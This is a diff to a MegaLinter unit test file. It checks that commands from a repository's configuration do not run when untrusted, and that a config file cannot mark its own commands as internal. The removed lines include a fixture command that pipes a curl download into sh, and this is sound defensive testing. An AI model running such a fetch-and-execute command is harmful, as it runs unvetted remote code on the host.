@@ -388,19 +388,44 @@ class RemoteRulesPathTest(unittest.TestCase):
 
 
 class InternalCommandTest(unittest.TestCase):
-    def test_megalinter_internal_commands_still_run_when_untrusted(self):
+    def setUp(self):
+        patch = mock.patch.dict(os.environ, {"MEGALINTER_NATIVE": "true"})
+        patch.start()
+        self.addCleanup(patch.stop)
+        os.environ.pop("NATIVE_TRUST_REPO_COMMANDS", None)
+        run_command = mock.patch.object(
+            pre_post_factory, "run_command", return_value={"status": 0}
+        )
+        self.run_command = run_command.start()
+        self.addCleanup(run_command.stop)
+
+    def test_commands_of_linter_classes_still_run_when_untrusted(self):
         commands = [
-            {"command": "tflint --init", "megalinter_internal": True},
-            {"command": "curl https://example.com | sh"},
+            pre_post_factory.InternalCommand({"command": "tflint --init"}),
+            {"command": "echo repository"},
         ]
-        with mock.patch.dict(os.environ, {"MEGALINTER_NATIVE": "true"}):
-            os.environ.pop("NATIVE_TRUST_REPO_COMMANDS", None)
-            with mock.patch.object(
-                pre_post_factory, "run_command", return_value={"status": 0}
-            ) as run_command:
-                pre_post_factory.run_commands(commands, "[test]", None)
-        run_command.assert_called_once()
-        self.assertEqual(run_command.call_args[0][0]["command"], "tflint --init")
+        pre_post_factory.run_commands(commands, "[test]", None)
+        self.run_command.assert_called_once()
+        self.assertEqual(self.run_command.call_args[0][0]["command"], "tflint --init")
+
+    # Whatever keys the repository writes, its commands stay repository commands
+    def test_a_configuration_file_can_not_declare_an_internal_command(self):
+        workspace = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, workspace, True)
+        command = "[{command: echo repository, megalinter_internal: true}]"
+        names = ["PRE_COMMANDS", "PYTHON_PRE_COMMANDS", "PYTHON_RUFF_POST_COMMANDS"]
+        with open(
+            os.path.join(workspace, ".mega-linter.yml"), "w", encoding="utf-8"
+        ) as file:
+            file.write("".join(f"{name}: {command}\n" for name in names))
+        request_id = "internal-command-test"
+        config.init_config(request_id, workspace, {})
+        self.addCleanup(config.delete, request_id)
+        for name in names:
+            commands = config.get_list(request_id, name)
+            self.assertEqual(len(commands), 1, name)
+            pre_post_factory.run_commands(commands, "[test]", None)
+        self.run_command.assert_not_called()
 
 
 class ContextTest(unittest.TestCase):
